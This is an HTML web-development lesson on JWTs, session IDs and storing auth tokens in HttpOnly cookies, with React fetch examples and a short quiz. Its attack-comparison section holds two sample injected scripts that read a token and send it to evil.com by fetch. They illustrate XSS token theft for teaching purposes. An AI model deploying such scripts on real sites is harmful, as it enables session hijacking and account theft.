@@ -1,0 +1,532 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Lesson 5: Tokens and Cookies</title>
+  <link rel="stylesheet" href="../assets/lesson.css">
+</head>
+<body>
+
+<button class="theme-toggle" id="themeToggle" aria-label="Toggle dark mode">🌓</button>
+
+<nav class="sidebar">
+  <h3>Lessons</h3>
+  <ul>
+    <li><a href="0001-what-cookies-are.html">1. What Cookies Are</a></li>
+    <li><a href="0002-cookie-attributes.html">2. Cookie Attributes</a></li>
+    <li><a href="0003-cookie-security-attributes.html">3. Security Attributes</a></li>
+    <li><a href="0004-cookies-vs-storage.html">4. Cookies vs Storage</a></li>
+    <li><strong>5. Tokens &amp; Cookies</strong></li>
+    <li><a href="0006-cookie-debugging.html">6. Cookie Debugging</a></li>
+    <li><a href="0007-react-httpOnly-patterns.html">7. React + HttpOnly</a></li>
+    <li><a href="0008-best-practices.html">8. Best Practices</a></li>
+  </ul>
+  <h3 style="margin-top:1.5rem">In This Lesson</h3>
+  <ul>
+    <li><a href="#what-is-a-token">What Is a Token (JWT)?</a></li>
+    <li><a href="#jwt-structure">JWT Structure</a></li>
+    <li><a href="#why-not-sessions">Why Not Just Session IDs?</a></li>
+    <li><a href="#storage-decision">Where to Store Tokens</a></li>
+    <li><a href="#react-auth-pattern">The React Auth Pattern</a></li>
+    <li><a href="#access-refresh">Access + Refresh Tokens</a></li>
+    <li><a href="#attack-comparison">Attack Comparison</a></li>
+    <li><a href="#quiz">Check Yourself</a></li>
+    <li><a href="#key-takeaways">Key Takeaways</a></li>
+  </ul>
+</nav>
+
+<main>
+  <h1>Tokens and Cookies</h1>
+  <p class="subtitle">Lesson 5 — JWT, authentication, and where to store tokens</p>
+
+  <section id="what-is-a-token">
+    <h2>What Is a Token (JWT)?</h2>
+    <p>
+      A JSON Web Token (JWT, pronounced "jot") is a signed piece of data that carries claims about a user.
+      It's a compact, URL-safe way to represent information that can be verified and trusted.
+    </p>
+    <p>
+      Think of it like a concert wristband. When you buy a ticket, the staff gives you a wristband with
+      your name and access level printed on it. You wear it, and any security guard can glance at it and
+      know you have access — without checking a computer.
+    </p>
+    <p>A JWT has three parts separated by dots:</p>
+
+    <pre><code>eyJhbGciOiJIUzI1NiJ9.eyJ1c2VySWQiOiIxMjM0NSJ9.SflKxwRJSMeKKF2QT4fwpMeJf36POk6yJV_adQssw5c</code></pre>
+
+    <p>That looks like gibberish, but it's actually three Base64-encoded segments:</p>
+    <ol style="margin-left:1.5rem; margin-bottom:1.2rem;">
+      <li><strong>Header</strong> — algorithm used to sign (e.g., <code>HS256</code>), token type</li>
+      <li><strong>Payload</strong> — the data: user ID, role, expiration time, etc.</li>
+      <li><strong>Signature</strong> — proves the token is authentic and hasn't been tampered with</li>
+    </ol>
+
+    <div class="callout callout-warning">
+      <strong>Security note</strong>
+      JWTs are <strong>NOT encrypted</strong> — anyone can decode the payload by Base64-decoding it.
+      The signature only proves it hasn't been modified. Never put secrets (passwords, API keys) in a JWT payload.
+    </div>
+  </section>
+
+  <section id="jwt-structure">
+    <h2>JWT Structure Diagram</h2>
+
+    <div class="diagram">
+      <svg viewBox="0 0 700 280" xmlns="http://www.w3.org/2000/svg" style="max-width:600px">
+        <!-- Header -->
+        <rect x="20" y="40" width="200" height="80" rx="8" fill="#3498db" opacity="0.15" stroke="#3498db" stroke-width="1.5"/>
+        <text x="120" y="65" text-anchor="middle" font-family="sans-serif" font-size="13" font-weight="600" fill="#2c3e50">Header</text>
+        <text x="120" y="82" text-anchor="middle" font-family="monospace" font-size="9" fill="#3498db">{</text>
+        <text x="120" y="95" text-anchor="middle" font-family="monospace" font-size="9" fill="#3498db">"alg": "HS256"</text>
+        <text x="120" y="108" text-anchor="middle" font-family="monospace" font-size="9" fill="#3498db">}</text>
+
+        <!-- Dot 1 -->
+        <text x="235" y="85" text-anchor="middle" font-family="sans-serif" font-size="24" fill="#999">.</text>
+
+        <!-- Payload -->
+        <rect x="250" y="40" width="200" height="80" rx="8" fill="#2ecc71" opacity="0.15" stroke="#2ecc71" stroke-width="1.5"/>
+        <text x="350" y="65" text-anchor="middle" font-family="sans-serif" font-size="13" font-weight="600" fill="#2c3e50">Payload</text>
+        <text x="350" y="82" text-anchor="middle" font-family="monospace" font-size="9" fill="#27ae60">{</text>
+        <text x="350" y="95" text-anchor="middle" font-family="monospace" font-size="9" fill="#27ae60">"userId": "12345"</text>
+        <text x="350" y="108" text-anchor="middle" font-family="monospace" font-size="9" fill="#27ae60">}</text>
+
+        <!-- Dot 2 -->
+        <text x="465" y="85" text-anchor="middle" font-family="sans-serif" font-size="24" fill="#999">.</text>
+
+        <!-- Signature -->
+        <rect x="480" y="40" width="200" height="80" rx="8" fill="#e74c3c" opacity="0.15" stroke="#e74c3c" stroke-width="1.5"/>
+        <text x="580" y="65" text-anchor="middle" font-family="sans-serif" font-size="13" font-weight="600" fill="#2c3e50">Signature</text>
+        <text x="580" y="82" text-anchor="middle" font-family="monospace" font-size="9" fill="#c0392b">HMAC-SHA256(</text>
+        <text x="580" y="95" text-anchor="middle" font-family="monospace" font-size="9" fill="#c0392b">  header + payload,</text>
+        <text x="580" y="108" text-anchor="middle" font-family="monospace" font-size="9" fill="#c0392b">  secret_key</text>
+        <text x="580" y="121" text-anchor="middle" font-family="monospace" font-size="9" fill="#c0392b">)</text>
+
+        <!-- Labels -->
+        <text x="120" y="150" text-anchor="middle" font-family="sans-serif" font-size="10" fill="#777">Algorithm + Type</text>
+        <text x="350" y="150" text-anchor="middle" font-family="sans-serif" font-size="10" fill="#777">User data + expiry</text>
+        <text x="580" y="150" text-anchor="middle" font-family="sans-serif" font-size="10" fill="#777">Proves authenticity</text>
+
+        <!-- Arrow: server signs -->
+        <line x1="580" y1="165" x2="580" y2="195" stroke="#e74c3c" stroke-width="1.5" marker-end="url(#arrow-red)"/>
+        <text x="580" y="215" text-anchor="middle" font-family="sans-serif" font-size="10" fill="#e74c3c">Server signs this</text>
+
+        <!-- Arrow: client presents -->
+        <rect x="20" y="220" width="140" height="40" rx="6" fill="#3498db" opacity="0.1" stroke="#3498db" stroke-width="1"/>
+        <text x="90" y="245" text-anchor="middle" font-family="sans-serif" font-size="10" fill="#3498db">Client presents token</text>
+        <line x1="160" y1="240" x2="480" y2="85" stroke="#3498db" stroke-width="1" stroke-dasharray="4" marker-end="url(#arrow-blue)"/>
+
+        <text x="350" y="270" text-anchor="middle" font-family="sans-serif" font-size="11" fill="#999" font-style="italic">The server can verify this without a database lookup</text>
+
+        <defs>
+          <marker id="arrow-blue" markerWidth="8" markerHeight="6" refX="8" refY="3" orient="auto">
+            <polygon points="0 0, 8 3, 0 6" fill="#3498db"/>
+          </marker>
+          <marker id="arrow-red" markerWidth="8" markerHeight="6" refX="8" refY="3" orient="auto">
+            <polygon points="0 0, 8 3, 0 6" fill="#e74c3c"/>
+          </marker>
+        </defs>
+      </svg>
+    </div>
+
+    <div class="callout callout-note">
+      <strong>Key insight</strong>
+      The server can verify a JWT by recomputing the signature with its secret key. If the signature
+      matches, the token is valid. No database lookup needed — that's what makes JWTs <strong>stateless</strong>.
+    </div>
+  </section>
+
+  <section id="why-not-sessions">
+    <h2>Why Not Just Session IDs?</h2>
+    <p>There are two main approaches to keeping a user logged in:</p>
+
+    <table style="width:100%; border-collapse:collapse; margin:1rem 0;">
+      <thead>
+        <tr style="border-bottom:2px solid #ddd;">
+          <th style="text-align:left; padding:0.6rem;"></th>
+          <th style="text-align:left; padding:0.6rem;">Session ID (Cookie)</th>
+          <th style="text-align:left; padding:0.6rem;">JWT (Cookie)</th>
+        </tr>
+      </thead>
+      <tbody>
+        <tr style="border-bottom:1px solid #eee;">
+          <td style="padding:0.6rem;"><strong>What's stored</strong></td>
+          <td style="padding:0.6rem;">Random ID in cookie</td>
+          <td style="padding:0.6rem;">Signed data in cookie</td>
+        </tr>
+        <tr style="border-bottom:1px solid #eee;">
+          <td style="padding:0.6rem;"><strong>Server stores</strong></td>
+          <td style="padding:0.6rem;">Full session data</td>
+          <td style="padding:0.6rem;">Nothing (stateless)</td>
+        </tr>
+        <tr style="border-bottom:1px solid #eee;">
+          <td style="padding:0.6rem;"><strong>Verification</strong></td>
+          <td style="padding:0.6rem;">Look up in DB/cache</td>
+          <td style="padding:0.6rem;">Verify signature</td>
+        </tr>
+        <tr style="border-bottom:1px solid #eee;">
+          <td style="padding:0.6rem;"><strong>Scalability</strong></td>
+          <td style="padding:0.6rem;">Hard (shared store needed)</td>
+          <td style="padding:0.6rem;">Easy (no shared state)</td>
+        </tr>
+        <tr>
+          <td style="padding:0.6rem;"><strong>Revocation</strong></td>
+          <td style="padding:0.6rem;">Easy (delete from store)</td>
+          <td style="padding:0.6rem;">Hard (must wait for expiry)</td>
+        </tr>
+      </tbody>
+    </table>
+
+    <p>
+      Session IDs work well for traditional server-rendered apps. JWTs shine in
+      <strong>distributed systems</strong> — microservices, serverless functions, mobile apps —
+      where there's no central session store.
+    </p>
+  </section>
+
+  <section id="storage-decision">
+    <h2>Where to Store Tokens — The Critical Decision</h2>
+    <p>
+      Once you decide to use JWTs, the most important question is: <em>where do you store them on the client?</em>
+      This choice has huge security implications.
+    </p>
+
+    <div style="display:grid; grid-template-columns:1fr 1fr; gap:1rem; margin:1.5rem 0;">
+      <div style="padding:1rem; border:1.5px solid #e74c3c; border-radius:8px; background:#e74c3c08;">
+        <h3 style="color:#c0392b; margin-top:0;">Option A: localStorage</h3>
+        <ul style="margin-left:1rem; font-size:0.95rem;">
+          <li>Accessible via <code>localStorage.getItem('token')</code></li>
+          <li>Vulnerable to <strong>XSS</strong>: any injected JS can steal it</li>
+          <li>Simple to implement</li>
+          <li style="color:#c0392b; font-weight:600;">NOT recommended for auth tokens</li>
+        </ul>
+      </div>
+
+      <div style="padding:1rem; border:1.5px solid #2ecc71; border-radius:8px; background:#2ecc7108;">
+        <h3 style="color:#27ae60; margin-top:0;">Option B: HttpOnly Cookie</h3>
+        <ul style="margin-left:1rem; font-size:0.95rem;">
+          <li>Invisible to JavaScript entirely</li>
+          <li>Browser sends it automatically with every request</li>
+          <li>Protected from XSS attacks</li>
+          <li style="color:#27ae60; font-weight:600;">RECOMMENDED for auth tokens</li>
+        </ul>
+      </div>
+    </div>
+
+    <div class="callout callout-tip">
+      <strong>The rule of thumb</strong>
+      If the token is for <strong>authentication</strong>, always use an HttpOnly cookie.
+      If the token is non-sensitive (like a user preference or feature flag), localStorage is fine.
+    </div>
+  </section>
+
+  <section id="react-auth-pattern">
+    <h2>The React Auth Pattern with HttpOnly Cookies</h2>
+    <p>
+      Here's the complete flow for a React app using HttpOnly cookies for authentication.
+      Notice how React never sees or stores the token — the browser handles everything.
+    </p>
+
+    <div class="diagram">
+      <svg viewBox="0 0 700 400" xmlns="http://www.w3.org/2000/svg" style="max-width:600px">
+        <!-- React App -->
+        <rect x="20" y="30" width="160" height="50" rx="8" fill="#3498db" opacity="0.15" stroke="#3498db" stroke-width="1.5"/>
+        <text x="100" y="55" text-anchor="middle" font-family="sans-serif" font-size="12" font-weight="600" fill="#2c3e50">React App</text>
+        <text x="100" y="70" text-anchor="middle" font-family="sans-serif" font-size="9" fill="#777">(Browser)</text>
+
+        <!-- Server -->
+        <rect x="520" y="30" width="160" height="50" rx="8" fill="#e74c3c" opacity="0.15" stroke="#e74c3c" stroke-width="1.5"/>
+        <text x="600" y="55" text-anchor="middle" font-family="sans-serif" font-size="12" font-weight="600" fill="#2c3e50">Server</text>
+        <text x="600" y="70" text-anchor="middle" font-family="sans-serif" font-size="9" fill="#777">(API)</text>
+
+        <!-- Step 1 -->
+        <line x1="180" y1="55" x2="520" y2="55" stroke="#3498db" stroke-width="1.5" marker-end="url(#arrow-blue2)"/>
+        <text x="350" y="45" text-anchor="middle" font-family="sans-serif" font-size="9" fill="#3498db">1. POST /api/login</text>
+
+        <!-- Step 2 -->
+        <line x1="520" y1="85" x2="180" y2="85" stroke="#e74c3c" stroke-width="1.5" marker-end="url(#arrow-red2)"/>
+        <text x="350" y="105" text-anchor="middle" font-family="sans-serif" font-size="9" fill="#e74c3c">2. Set-Cookie: token=eyJ... (HttpOnly)</text>
+
+        <!-- Cookie jar -->
+        <rect x="40" y="120" width="140" height="40" rx="6" fill="#f39c12" opacity="0.2" stroke="#f39c12" stroke-width="1" stroke-dasharray="4"/>
+        <text x="110" y="145" text-anchor="middle" font-family="sans-serif" font-size="10" fill="#e67e22">Cookie Jar (HttpOnly)</text>
+
+        <!-- X through JS -->
+        <line x1="40" y1="170" x2="180" y2="170" stroke="#e74c3c" stroke-width="2"/>
+        <text x="110" y="185" text-anchor="middle" font-family="sans-serif" font-size="9" fill="#e74c3c">JavaScript cannot read this!</text>
+
+        <!-- Step 3 -->
+        <line x1="180" y1="210" x2="520" y2="210" stroke="#3498db" stroke-width="1.5" marker-end="url(#arrow-blue2)"/>
+        <text x="350" y="200" text-anchor="middle" font-family="sans-serif" font-size="9" fill="#3498db">3. GET /api/data (cookie sent automatically)</text>
+
+        <!-- Step 4 -->
+        <line x1="520" y1="240" x2="180" y2="240" stroke="#e74c3c" stroke-width="1.5" marker-end="url(#arrow-red2)"/>
+        <text x="350" y="260" text-anchor="middle" font-family="sans-serif" font-size="9" fill="#e74c3c">4. Server verifies JWT, returns data</text>
+
+        <!-- Step 5 -->
+        <line x1="180" y1="290" x2="520" y2="290" stroke="#3498db" stroke-width="1.5" marker-end="url(#arrow-blue2)"/>
+        <text x="350" y="280" text-anchor="middle" font-family="sans-serif" font-size="9" fill="#3498db">5. POST /api/logout</text>
+
+        <!-- Step 6 -->
+        <line x1="520" y1="320" x2="180" y2="320" stroke="#e74c3c" stroke-width="1.5" marker-end="url(#arrow-red2)"/>
+        <text x="350" y="340" text-anchor="middle" font-family="sans-serif" font-size="9" fill="#e74c3c">6. Set-Cookie: token=; Max-Age=0 (clear)</text>
+
+        <text x="350" y="385" text-anchor="middle" font-family="sans-serif" font-size="11" fill="#999" font-style="italic">React never stores the token — the browser handles it all</text>
+
+        <defs>
+          <marker id="arrow-blue2" markerWidth="8" markerHeight="6" refX="8" refY="3" orient="auto">
+            <polygon points="0 0, 8 3, 0 6" fill="#3498db"/>
+          </marker>
+          <marker id="arrow-red2" markerWidth="8" markerHeight="6" refX="8" refY="3" orient="auto">
+            <polygon points="0 0, 8 3, 0 6" fill="#e74c3c"/>
+          </marker>
+        </defs>
+      </svg>
+    </div>
+
+    <h3>React Code</h3>
+    <p>The key detail: <code>credentials: 'include'</code> tells the browser to send cookies with cross-origin requests too.</p>
+
+<pre><code>// Login
+const handleLogin = async (email, password) =&gt; {
+  const res = await fetch('/api/login', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ email, password }),
+    credentials: 'include' // important for cookies
+  });
+  // Server sets HttpOnly cookie — React doesn't see it
+  if (res.ok) navigate('/dashboard');
+};
+
+// Any authenticated request
+const fetchData = async () =&gt; {
+  const res = await fetch('/api/data', {
+    credentials: 'include' // cookie sent automatically
+  });
+  return res.json();
+};
+
+// Logout
+const handleLogout = async () =&gt; {
+  await fetch('/api/logout', { credentials: 'include' });
+  // Server clears the cookie
+};</code></pre>
+
+    <div class="callout callout-note">
+      <strong>Key insight</strong>
+      React doesn't need to store the token, read the token, or pass the token. The browser
+      automatically attaches the cookie to every request. This is the entire point of HttpOnly cookies.
+    </div>
+  </section>
+
+  <section id="access-refresh">
+    <h2>Access Token + Refresh Token Pattern</h2>
+    <p>
+      If an attacker steals an auth token, you want it to be useless quickly. The solution: use two tokens
+      with different lifetimes.
+    </p>
+
+    <div class="diagram">
+      <svg viewBox="0 0 700 200" xmlns="http://www.w3.org/2000/svg" style="max-width:600px">
+        <!-- Access Token -->
+        <rect x="20" y="30" width="300" height="80" rx="8" fill="#f39c12" opacity="0.15" stroke="#f39c12" stroke-width="1.5"/>
+        <text x="170" y="55" text-anchor="middle" font-family="sans-serif" font-size="13" font-weight="600" fill="#e67e22">Access Token</text>
+        <text x="170" y="72" text-anchor="middle" font-family="sans-serif" font-size="10" fill="#777">Expires in 15 minutes</text>
+        <text x="170" y="88" text-anchor="middle" font-family="sans-serif" font-size="10" fill="#777">Used for every API request</text>
+        <text x="170" y="104" text-anchor="middle" font-family="monospace" font-size="9" fill="#f39c12">HttpOnly cookie</text>
+
+        <!-- Refresh Token -->
+        <rect x="380" y="30" width="300" height="80" rx="8" fill="#9b59b6" opacity="0.15" stroke="#9b59b6" stroke-width="1.5"/>
+        <text x="530" y="55" text-anchor="middle" font-family="sans-serif" font-size="13" font-weight="600" fill="#8e44ad">Refresh Token</text>
+        <text x="530" y="72" text-anchor="middle" font-family="sans-serif" font-size="10" fill="#777">Expires in 7 days</text>
+        <text x="530" y="88" text-anchor="middle" font-family="sans-serif" font-size="10" fill="#777">Used only to get new access tokens</text>
+        <text x="530" y="104" text-anchor="middle" font-family="monospace" font-size="9" fill="#9b59b6">HttpOnly cookie</text>
+
+        <!-- Flow -->
+        <text x="350" y="150" text-anchor="middle" font-family="sans-serif" font-size="10" fill="#777">When access token expires:</text>
+        <line x1="350" y1="160" x2="530" y2="160" stroke="#9b59b6" stroke-width="1.5" stroke-dasharray="4" marker-end="url(#arrow-purple)"/>
+        <text x="440" y="178" text-anchor="middle" font-family="sans-serif" font-size="9" fill="#9b59b6">POST /api/refresh</text>
+        <line x1="530" y1="185" x2="170" y2="185" stroke="#f39c12" stroke-width="1.5" stroke-dasharray="4" marker-end="url(#arrow-orange)"/>
+        <text x="350" y="198" text-anchor="middle" font-family="sans-serif" font-size="9" fill="#f39c12">New access token returned</text>
+
+        <defs>
+          <marker id="arrow-purple" markerWidth="8" markerHeight="6" refX="8" refY="3" orient="auto">
+            <polygon points="0 0, 8 3, 0 6" fill="#9b59b6"/>
+          </marker>
+          <marker id="arrow-orange" markerWidth="8" markerHeight="6" refX="8" refY="3" orient="auto">
+            <polygon points="0 0, 8 3, 0 6" fill="#f39c12"/>
+          </marker>
+        </defs>
+      </svg>
+    </div>
+
+    <p>Both cookies, both HttpOnly:</p>
+    <ul style="margin-left:1.5rem; margin-bottom:1.2rem;">
+      <li><strong>Short-lived access token</strong> (15 min) — used for API requests</li>
+      <li><strong>Longer-lived refresh token</strong> (7 days) — used only when access token expires</li>
+      <li>When the access token expires, React calls <code>/api/refresh</code> — the refresh cookie is sent automatically, and the server returns a new access token cookie</li>
+      <li>If the refresh token is stolen, it expires in a few days — limiting the damage</li>
+    </ul>
+
+    <div class="callout callout-note">
+      <strong>Key insight</strong>
+      The refresh token is like a spare key stored in a safe. You only use it when your primary key
+      (access token) stops working, and it expires on its own schedule. Both are HttpOnly cookies.
+    </div>
+  </section>
+
+  <section id="attack-comparison">
+    <h2>Attack Comparison: localStorage vs HttpOnly Cookie</h2>
+    <p>Here's what happens when an attacker injects malicious JavaScript (XSS) into your page:</p>
+
+    <div style="display:grid; grid-template-columns:1fr 1fr; gap:1rem; margin:1.5rem 0;">
+      <div style="padding:1rem; border:1.5px solid #e74c3c; border-radius:8px; background:#e74c3c08;">
+        <h3 style="color:#c0392b; margin-top:0;">localStorage Attack</h3>
+<pre style="font-size:0.85rem;"><code>&lt;script&gt;
+// Attacker injects this script
+const token = localStorage.getItem('token');
+fetch('https://evil.com/steal?token=' + token);
+&lt;/script&gt;</code></pre>
+        <p style="font-size:0.9rem; color:#c0392b;"><strong>Result:</strong> Token stolen instantly. Attacker can impersonate the user.</p>
+      </div>
+
+      <div style="padding:1rem; border:1.5px solid #2ecc71; border-radius:8px; background:#2ecc7108;">
+        <h3 style="color:#27ae60; margin-top:0;">HttpOnly Cookie Attack</h3>
+<pre style="font-size:0.85rem;"><code>&lt;script&gt;
+// Attacker injects this script
+const token = document.cookie; // HttpOnly cookies
+// are NOT here! Empty or only non-auth cookies.
+fetch('https://evil.com/steal?token=' + token);
+&lt;/script&gt;</code></pre>
+        <p style="font-size:0.9rem; color:#27ae60;"><strong>Result:</strong> Token is invisible to JavaScript. Attack fails.</p>
+      </div>
+    </div>
+
+    <p>The <code>HttpOnly</code> flag means the cookie is <strong>completely invisible</strong> to <code>document.cookie</code> and any JavaScript. The browser sends it with HTTP requests, but JavaScript cannot read it — period.</p>
+  </section>
+
+  <section id="quiz">
+    <h2>Check Yourself</h2>
+
+    <div class="quiz" id="quiz1">
+      <h4>Quiz 1</h4>
+      <p>Why are JWTs <strong>NOT</strong> considered encrypted?</p>
+      <ul class="quiz-options">
+        <li data-correct="false">They use weak encryption algorithms</li>
+        <li data-correct="true">Anyone can Base64-decode the payload — the signature only prevents tampering</li>
+        <li data-correct="false">They don't use HTTPS</li>
+        <li data-correct="false">The payload is compressed, not encrypted</li>
+      </ul>
+      <div class="quiz-feedback"></div>
+    </div>
+
+    <div class="quiz" id="quiz2">
+      <h4>Quiz 2</h4>
+      <p>Why is HttpOnly a better choice than localStorage for storing auth tokens?</p>
+      <ul class="quiz-options">
+        <li data-correct="false">HttpOnly cookies are faster</li>
+        <li data-correct="false">localStorage has a size limit</li>
+        <li data-correct="true">HttpOnly cookies are invisible to JavaScript, blocking XSS theft</li>
+        <li data-correct="false">HttpOnly cookies work offline</li>
+      </ul>
+      <div class="quiz-feedback"></div>
+    </div>
+
+    <div class="quiz" id="quiz3">
+      <h4>Quiz 3</h4>
+      <p>In React, what does <code>credentials: 'include'</code> do in a fetch call?</p>
+      <ul class="quiz-options">
+        <li data-correct="false">Sends the user's password with the request</li>
+        <li data-correct="true">Tells the browser to include cookies with the request</li>
+        <li data-correct="false">Adds a JWT token to the Authorization header</li>
+        <li data-correct="false">Enables caching of the response</li>
+      </ul>
+      <div class="quiz-feedback"></div>
+    </div>
+  </section>
+
+  <section id="key-takeaways">
+    <h2>Key Takeaways</h2>
+    <ul style="margin-left:1.5rem;">
+      <li>A JWT is a signed (not encrypted) token: header, payload, signature.</li>
+      <li>JWTs are <strong>stateless</strong> — the server verifies without a database lookup.</li>
+      <li>Session IDs: server stores data, cookie holds the key. JWTs: all data is in the token itself.</li>
+      <li><strong>Never store auth tokens in localStorage</strong> — use HttpOnly cookies.</li>
+      <li>The React Auth Pattern: server sets the cookie, React uses <code>credentials: 'include'</code>, browser handles the rest.</li>
+      <li>Access + Refresh pattern: short-lived access token + long-lived refresh token, both HttpOnly cookies.</li>
+      <li>XSS attacks can steal localStorage tokens but <strong>cannot touch HttpOnly cookies</strong>.</li>
+    </ul>
+  </section>
+
+  <div class="read-more">
+    <strong>Primary sources:</strong>
+    <a href="https://developer.mozilla.org/en-US/docs/Web/HTTP/Cookies" target="_blank">MDN: Using HTTP cookies</a> — the definitive reference for cookie mechanics.<br>
+    <a href="https://jwt.io/introduction" target="_blank">JWT.io: Introduction</a> — official JWT documentation covering structure and verification.
+  </div>
+
+  <div class="callout callout-tip">
+    <strong>Questions?</strong>
+    Ask your teacher anything about this lesson. Token storage is one of the most common security mistakes in web development — understanding this distinction is critical.
+  </div>
+
+  <div class="nav-links">
+    <a href="0004-cookies-vs-storage.html">← Previous: Cookies vs Storage</a>
+    <a href="0006-cookie-debugging.html">Next: Cookie Debugging →</a>
+  </div>
+
+  <div class="footer">
+    Cookie Learning Workspace · Lesson 5 of ?
+  </div>
+</main>
+
+<script>
+(function() {
+  const toggle = document.getElementById('themeToggle');
+  const saved = localStorage.getItem('theme');
+  if (saved === 'dark') document.documentElement.setAttribute('data-theme', 'dark');
+  toggle.addEventListener('click', () => {
+    const isDark = document.documentElement.getAttribute('data-theme') === 'dark';
+    document.documentElement.setAttribute('data-theme', isDark ? '' : 'dark');
+    localStorage.setItem('theme', isDark ? 'light' : 'dark');
+  });
+})();
+
+document.querySelectorAll('.quiz').forEach(quiz => {
+  const options = quiz.querySelectorAll('.quiz-options li');
+  const feedback = quiz.querySelector('.quiz-feedback');
+
+  options.forEach(option => {
+    option.addEventListener('click', () => {
+      options.forEach(o => {
+        o.classList.add('disabled');
+        if (o.dataset.correct === 'true') o.classList.add('correct');
+      });
+
+      if (option.dataset.correct === 'true') {
+        feedback.className = 'quiz-feedback show correct';
+      } else {
+        option.classList.add('incorrect');
+        feedback.className = 'quiz-feedback show incorrect';
+      }
+
+      if (quiz.id === 'quiz1') {
+        feedback.textContent = option.dataset.correct === 'true'
+          ? 'Correct! JWTs are signed but not encrypted — anyone can decode the payload.'
+          : 'Not quite. JWTs use Base64 encoding (readable) with a signature (tamper-proof). The payload is visible.';
+      } else if (quiz.id === 'quiz2') {
+        feedback.textContent = option.dataset.correct === 'true'
+          ? 'Correct! HttpOnly cookies are invisible to JavaScript, protecting tokens from XSS attacks.'
+          : 'Not quite. HttpOnly cookies cannot be read by document.cookie or any JavaScript.';
+      } else if (quiz.id === 'quiz3') {
+        feedback.textContent = option.dataset.correct === 'true'
+          ? 'Correct! credentials: "include" tells the browser to send cookies even for cross-origin requests.'
+          : 'Not quite. The credentials: "include" option is what ensures cookies are sent with the request.';
+      }
+    });
+  });
+});
+</script>
+
+</body>
+</html>
